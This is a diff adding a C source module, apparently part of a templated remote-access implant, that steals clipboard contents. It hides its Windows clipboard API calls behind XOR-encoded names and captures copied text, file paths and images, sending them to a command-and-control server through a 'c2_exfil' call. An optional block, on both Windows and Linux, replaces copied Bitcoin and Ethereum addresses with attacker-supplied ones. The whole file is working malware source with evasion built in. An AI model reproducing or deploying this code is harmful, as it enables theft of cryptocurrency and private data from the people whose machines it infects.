@@ -1,0 +1,428 @@
+#include "mod_clipboard.h"
+#include "c2_exfil.h"
+
+#ifdef _WIN32
+#include <windows.h>
+#include <shellapi.h>
+#else
+#include <unistd.h>
+#include <stdio.h>
+#endif
+
+#include <string.h>
+#include <stdlib.h>
+#include <time.h>
+
+#define CLIP_BUF_SZ 65536
+#define FLUSH_SECS  {{ mod.poll_interval | default(5) }}
+
+static char   clip_buf[CLIP_BUF_SZ];
+static int    clip_pos   = 0;
+static char   last_clip[4096] = {0};
+static time_t last_flush = 0;
+#ifdef _WIN32
+static DWORD  last_seq   = 0;
+#endif
+static int    cb_force   = 0;
+
+#ifdef _WIN32
+/* ── Dynamic clipboard API resolution — hides clipboard functions from IAT ── */
+typedef DWORD  (WINAPI *_tGCSN)(void);
+typedef BOOL   (WINAPI *_tOC)(HWND);
+typedef BOOL   (WINAPI *_tCC)(void);
+typedef HANDLE (WINAPI *_tGCD)(UINT);
+typedef BOOL   (WINAPI *_tEC)(void);
+typedef HANDLE (WINAPI *_tSCD)(UINT, HANDLE);
+typedef HGLOBAL(WINAPI *_tGA)(UINT, SIZE_T);
+typedef LPVOID (WINAPI *_tGL)(HGLOBAL);
+typedef BOOL   (WINAPI *_tGU)(HGLOBAL);
+typedef SIZE_T (WINAPI *_tGSZ)(HGLOBAL);
+typedef UINT   (WINAPI *_tDQF)(HDROP, UINT, LPSTR, UINT);
+
+static _tGCSN _cb_p_gcsn;
+static _tOC   _cb_p_oc;
+static _tCC   _cb_p_cc;
+static _tGCD  _cb_p_gcd;
+static _tEC   _cb_p_ec;
+static _tSCD  _cb_p_scd;
+static _tGA   _cb_p_ga;
+static _tGL   _cb_p_gl;
+static _tGU   _cb_p_gu;
+static _tGSZ  _cb_p_gsz;
+static _tDQF  _cb_p_dqf;
+
+static const unsigned char _cb_xk[] = {{ cb_enc.key }};
+static void _cb_xd(char *o, const unsigned char *e, int n) {
+    for (int i = 0; i < n; i++) o[i] = (char)(e[i] ^ _cb_xk[i % {{ cb_enc.key_len }}]);
+}
+
+static const unsigned char _cb_n_u32[]  = {{ cb_enc.user32 }};
+static const unsigned char _cb_n_k32[]  = {{ cb_enc.k32 }};
+static const unsigned char _cb_n_sh32[] = {{ cb_enc.sh32 }};
+static const unsigned char _cb_n_gcsn[] = {{ cb_enc.gcsn }};
+static const unsigned char _cb_n_oc[]   = {{ cb_enc.oc }};
+static const unsigned char _cb_n_cc[]   = {{ cb_enc.cc }};
+static const unsigned char _cb_n_gcd[]  = {{ cb_enc.gcd }};
+static const unsigned char _cb_n_ec[]   = {{ cb_enc.ec }};
+static const unsigned char _cb_n_scd[]  = {{ cb_enc.scd }};
+static const unsigned char _cb_n_ga[]   = {{ cb_enc.ga }};
+static const unsigned char _cb_n_gl[]   = {{ cb_enc.gl }};
+static const unsigned char _cb_n_gu[]   = {{ cb_enc.gu }};
+static const unsigned char _cb_n_gsz[]  = {{ cb_enc.gsz }};
+static const unsigned char _cb_n_dqf[]  = {{ cb_enc.dqf }};
+
+static void _cb_resolve(void) {
+    char _b[40];
+    _cb_xd(_b, _cb_n_u32,  {{ cb_enc.user32_len }});  HMODULE _u32  = GetModuleHandleA(_b);
+    _cb_xd(_b, _cb_n_k32,  {{ cb_enc.k32_len }});     HMODULE _k32  = GetModuleHandleA(_b);
+    _cb_xd(_b, _cb_n_sh32, {{ cb_enc.sh32_len }});    HMODULE _sh32 = GetModuleHandleA(_b);
+    if (!_u32 || !_k32) return;
+
+    _cb_xd(_b, _cb_n_gcsn, {{ cb_enc.gcsn_len }});
+    _cb_p_gcsn = (_tGCSN)GetProcAddress(_u32, _b);
+    _cb_xd(_b, _cb_n_oc,   {{ cb_enc.oc_len }});
+    _cb_p_oc   = (_tOC)GetProcAddress(_u32, _b);
+    _cb_xd(_b, _cb_n_cc,   {{ cb_enc.cc_len }});
+    _cb_p_cc   = (_tCC)GetProcAddress(_u32, _b);
+    _cb_xd(_b, _cb_n_gcd,  {{ cb_enc.gcd_len }});
+    _cb_p_gcd  = (_tGCD)GetProcAddress(_u32, _b);
+    _cb_xd(_b, _cb_n_ec,   {{ cb_enc.ec_len }});
+    _cb_p_ec   = (_tEC)GetProcAddress(_u32, _b);
+    _cb_xd(_b, _cb_n_scd,  {{ cb_enc.scd_len }});
+    _cb_p_scd  = (_tSCD)GetProcAddress(_u32, _b);
+    _cb_xd(_b, _cb_n_ga,   {{ cb_enc.ga_len }});
+    _cb_p_ga   = (_tGA)GetProcAddress(_k32, _b);
+    _cb_xd(_b, _cb_n_gl,   {{ cb_enc.gl_len }});
+    _cb_p_gl   = (_tGL)GetProcAddress(_k32, _b);
+    _cb_xd(_b, _cb_n_gu,   {{ cb_enc.gu_len }});
+    _cb_p_gu   = (_tGU)GetProcAddress(_k32, _b);
+    _cb_xd(_b, _cb_n_gsz,  {{ cb_enc.gsz_len }});
+    _cb_p_gsz  = (_tGSZ)GetProcAddress(_k32, _b);
+    if (_sh32) {
+        _cb_xd(_b, _cb_n_dqf, {{ cb_enc.dqf_len }});
+        _cb_p_dqf = (_tDQF)GetProcAddress(_sh32, _b);
+    }
+}
+#endif
+
+int mod_clipboard_init(void) {
+    clip_pos     = 0;
+    last_flush   = 0;
+    last_clip[0] = '\0';
+#ifdef _WIN32
+    last_seq     = 0;
+    _cb_resolve();
+#endif
+    return 0;
+}
+
+void mod_clipboard_cleanup(void) {}
+
+static void clip_append(const char *data, int len) {
+    int room = CLIP_BUF_SZ - clip_pos - 1;
+    if (len > room) len = room;
+    if (len > 0) {
+        memcpy(clip_buf + clip_pos, data, len);
+        clip_pos += len;
+    }
+}
+
+#ifndef _WIN32
+static char *linux_get_clipboard(void) {
+    const char *cmds[] = {
+        "wl-paste --no-newline 2>/dev/null",
+        "wl-paste 2>/dev/null",
+        "xclip -selection clipboard -o 2>/dev/null",
+        "xsel --clipboard --output 2>/dev/null",
+        NULL
+    };
+    for (int i = 0; cmds[i]; i++) {
+        FILE *p = popen(cmds[i], "r");
+        if (!p) continue;
+        char *buf = (char *)malloc(4096);
+        if (!buf) { pclose(p); continue; }
+        int pos = 0;
+        while (pos < 4095) {
+            int n = (int)fread(buf + pos, 1, 4095 - pos, p);
+            if (n <= 0) break;
+            pos += n;
+        }
+        int rc = pclose(p);
+        if (rc == 0 && pos > 0) {
+            buf[pos] = '\0';
+            return buf;
+        }
+        free(buf);
+    }
+    return NULL;
+}
+
+{% if mod.crypto_hijack %}
+static void linux_set_clipboard(const char *text) {
+    const char *cmds[] = {
+        "wl-copy 2>/dev/null",
+        "xclip -selection clipboard 2>/dev/null",
+        "xsel --clipboard --input 2>/dev/null",
+        NULL
+    };
+    for (int i = 0; cmds[i]; i++) {
+        FILE *p = popen(cmds[i], "w");
+        if (!p) continue;
+        fwrite(text, 1, strlen(text), p);
+        if (pclose(p) == 0) return;
+    }
+}
+{% endif %}
+#endif
+
+int mod_clipboard_tick(const char *host, int port) {
+    (void)host; (void)port;
+#ifdef _WIN32
+    if (!_cb_p_gcsn || !_cb_p_oc || !_cb_p_cc || !_cb_p_gcd) goto check_flush;
+
+    DWORD seq = _cb_p_gcsn();
+    if (seq == last_seq) goto check_flush;
+    last_seq = seq;
+
+    if (!_cb_p_oc(NULL)) goto check_flush;
+
+{% if mod.crypto_hijack %}
+    {
+        char   hijack_utf8[4096] = {0};
+        int    got_hijack = 0;
+        const char *btc_rep = "{{ mod.btc_address }}";
+        const char *eth_rep = "{{ mod.eth_address }}";
+
+        HANDLE hUni = _cb_p_gcd(CF_UNICODETEXT);
+        if (hUni) {
+            WCHAR *wtext = (WCHAR *)(_cb_p_gl ? _cb_p_gl(hUni) : NULL);
+            if (wtext) {
+                WideCharToMultiByte(CP_UTF8, 0, wtext, -1,
+                                    hijack_utf8, sizeof(hijack_utf8)-1, NULL, NULL);
+                got_hijack = 1;
+                if (_cb_p_gu) _cb_p_gu(hUni);
+            }
+        }
+        if (!got_hijack) {
+            HANDLE hAnsi = _cb_p_gcd(CF_TEXT);
+            if (hAnsi) {
+                char *t = (char *)(_cb_p_gl ? _cb_p_gl(hAnsi) : NULL);
+                if (t) {
+                    strncpy(hijack_utf8, t, sizeof(hijack_utf8)-1);
+                    got_hijack = 1;
+                    if (_cb_p_gu) _cb_p_gu(hAnsi);
+                }
+            }
+        }
+
+        if (got_hijack && hijack_utf8[0]) {
+            int len = (int)strlen(hijack_utf8);
+
+            if (strcmp(hijack_utf8, btc_rep) == 0 || strcmp(hijack_utf8, eth_rep) == 0) {
+                _cb_p_cc();
+                goto check_flush;
+            }
+
+            if (btc_rep[0] && (hijack_utf8[0]=='1'||hijack_utf8[0]=='3'||
+                 (hijack_utf8[0]=='b'&&hijack_utf8[1]=='c'))&&len>=26&&len<=62) {
+                _cb_p_cc();
+                if (_cb_p_oc(NULL)) {
+                    if (_cb_p_ec) _cb_p_ec();
+                    if (_cb_p_ga && _cb_p_gl && _cb_p_gu && _cb_p_scd) {
+                        HGLOBAL hM = _cb_p_ga(GMEM_MOVEABLE, strlen(btc_rep)+1);
+                        if (hM) {
+                            char *p=(char*)_cb_p_gl(hM);
+                            if (p) { strcpy(p, btc_rep); _cb_p_gu(hM); _cb_p_scd(CF_TEXT, hM); }
+                        }
+                    }
+                    _cb_p_cc();
+                }
+                goto check_flush;
+            }
+
+            if (eth_rep[0] && hijack_utf8[0]=='0'&&hijack_utf8[1]=='x'&&len==42) {
+                _cb_p_cc();
+                if (_cb_p_oc(NULL)) {
+                    if (_cb_p_ec) _cb_p_ec();
+                    if (_cb_p_ga && _cb_p_gl && _cb_p_gu && _cb_p_scd) {
+                        HGLOBAL hM = _cb_p_ga(GMEM_MOVEABLE, strlen(eth_rep)+1);
+                        if (hM) {
+                            char *p=(char*)_cb_p_gl(hM);
+                            if (p) { strcpy(p, eth_rep); _cb_p_gu(hM); _cb_p_scd(CF_TEXT, hM); }
+                        }
+                    }
+                    _cb_p_cc();
+                }
+                goto check_flush;
+            }
+        }
+    }
+{% endif %}
+
+    if (!cb_force) { _cb_p_cc(); goto check_flush; }
+
+    {
+        char   text_utf8[4096] = {0};
+        int    got_text = 0;
+
+        HANDLE hUni = _cb_p_gcd(CF_UNICODETEXT);
+        if (hUni && _cb_p_gl) {
+            WCHAR *wtext = (WCHAR *)_cb_p_gl(hUni);
+            if (wtext) {
+                WideCharToMultiByte(CP_UTF8, 0, wtext, -1,
+                                    text_utf8, sizeof(text_utf8)-1, NULL, NULL);
+                got_text = 1;
+                if (_cb_p_gu) _cb_p_gu(hUni);
+            }
+        }
+        if (!got_text) {
+            HANDLE hAnsi = _cb_p_gcd(CF_TEXT);
+            if (hAnsi && _cb_p_gl) {
+                char *t = (char *)_cb_p_gl(hAnsi);
+                if (t) {
+                    strncpy(text_utf8, t, sizeof(text_utf8)-1);
+                    got_text = 1;
+                    if (_cb_p_gu) _cb_p_gu(hAnsi);
+                }
+            }
+        }
+
+        if (got_text && text_utf8[0] &&
+            strncmp(text_utf8, last_clip, sizeof(last_clip)-1) != 0) {
+            strncpy(last_clip, text_utf8, sizeof(last_clip)-1);
+
+            int hlen = (int)strlen("[TEXT]\n");
+            clip_append("[TEXT]\n", hlen);
+            clip_append(text_utf8, (int)strlen(text_utf8));
+            clip_append("\n", 1);
+        }
+    }
+
+    {
+        HANDLE hDrop = _cb_p_gcd(CF_HDROP);
+        if (hDrop && _cb_p_gl && _cb_p_gu && _cb_p_dqf) {
+            HDROP hd = (HDROP)_cb_p_gl(hDrop);
+            if (hd) {
+                UINT n = _cb_p_dqf(hd, 0xFFFFFFFF, NULL, 0);
+                clip_append("[FILES]\n", 8);
+                for (UINT i = 0; i < n && clip_pos < CLIP_BUF_SZ - 520; i++) {
+                    char path[512] = {0};
+                    _cb_p_dqf(hd, i, path, sizeof(path));
+                    clip_append(path, (int)strlen(path));
+                    clip_append("\n", 1);
+                }
+                _cb_p_gu(hDrop);
+            }
+        }
+    }
+
+    {
+        HANDLE hDib = _cb_p_gcd(CF_DIB);
+        if (hDib && _cb_p_gl && _cb_p_gu && _cb_p_gsz) {
+            BITMAPINFOHEADER *bih = (BITMAPINFOHEADER *)_cb_p_gl(hDib);
+            if (bih) {
+                SIZE_T dib_sz = _cb_p_gsz(hDib);
+
+                int file_sz = 14 + (int)dib_sz;
+                unsigned char *bmp = (unsigned char *)malloc(file_sz);
+                if (bmp) {
+
+                    bmp[0]='B'; bmp[1]='M';
+                    *(DWORD *)(bmp+2)  = (DWORD)file_sz;
+                    *(WORD  *)(bmp+6)  = 0;
+                    *(WORD  *)(bmp+8)  = 0;
+
+                    DWORD clr_used = bih->biClrUsed;
+                    if (!clr_used && bih->biBitCount <= 8)
+                        clr_used = (DWORD)(1u << bih->biBitCount);
+                    *(DWORD *)(bmp+10) = 14 + bih->biSize + clr_used * 4;
+                    memcpy(bmp + 14, bih, dib_sz);
+                    _cb_p_cc();
+                    c2_exfil("CLIPBOARD_IMG", (const char *)bmp, file_sz);
+                    free(bmp);
+                    _cb_p_gu(hDib);
+                    goto check_flush;
+                }
+                _cb_p_gu(hDib);
+            }
+        }
+    }
+
+    _cb_p_cc();
+
+check_flush:
+    {
+        time_t now = time(NULL);
+        if (clip_pos > 0 && (now - last_flush) >= FLUSH_SECS) {
+            c2_exfil("CLIPBOARD", clip_buf, clip_pos);
+            clip_pos   = 0;
+            last_flush = now;
+        }
+        cb_force = 0;
+    }
+#else
+    {
+        char *text = linux_get_clipboard();
+        if (text && text[0]) {
+{% if mod.crypto_hijack %}
+            {
+                int len = (int)strlen(text);
+                const char *btc_rep = "{{ mod.btc_address }}";
+                const char *eth_rep = "{{ mod.eth_address }}";
+
+                if (strcmp(text, btc_rep) != 0 && strcmp(text, eth_rep) != 0) {
+                    if (btc_rep[0] && (text[0]=='1'||text[0]=='3'||
+                         (text[0]=='b'&&text[1]=='c'))&&len>=26&&len<=62) {
+                        linux_set_clipboard(btc_rep);
+                        free(text);
+                        goto linux_flush;
+                    }
+                    if (eth_rep[0] && text[0]=='0'&&text[1]=='x'&&len==42) {
+                        linux_set_clipboard(eth_rep);
+                        free(text);
+                        goto linux_flush;
+                    }
+                }
+            }
+{% endif %}
+            if (cb_force && strncmp(text, last_clip, sizeof(last_clip)-1) != 0) {
+                strncpy(last_clip, text, sizeof(last_clip)-1);
+                clip_append("[TEXT]\n", 7);
+                clip_append(text, (int)strlen(text));
+                clip_append("\n", 1);
+            }
+        }
+        if (text) free(text);
+    }
+
+{% if mod.crypto_hijack %}
+linux_flush:
+{% endif %}
+    {
+        time_t now = time(NULL);
+        if (clip_pos > 0 && (now - last_flush) >= FLUSH_SECS) {
+            c2_exfil("CLIPBOARD", clip_buf, clip_pos);
+            clip_pos   = 0;
+            last_flush = now;
+        }
+        cb_force = 0;
+    }
+#endif
+    return 0;
+}
+
+int mod_clipboard_trigger(const char *host, int port) {
+    cb_force   = 1;
+#ifdef _WIN32
+    last_seq   = 0;
+#endif
+    last_flush = 0;
+    return mod_clipboard_tick(host, port);
+}
+
+int mod_clipboard_drain(char *out, int out_sz) {
+    int n = clip_pos < out_sz ? clip_pos : out_sz;
+    memcpy(out, clip_buf, n);
+    clip_pos = 0;
+    return n;
+}
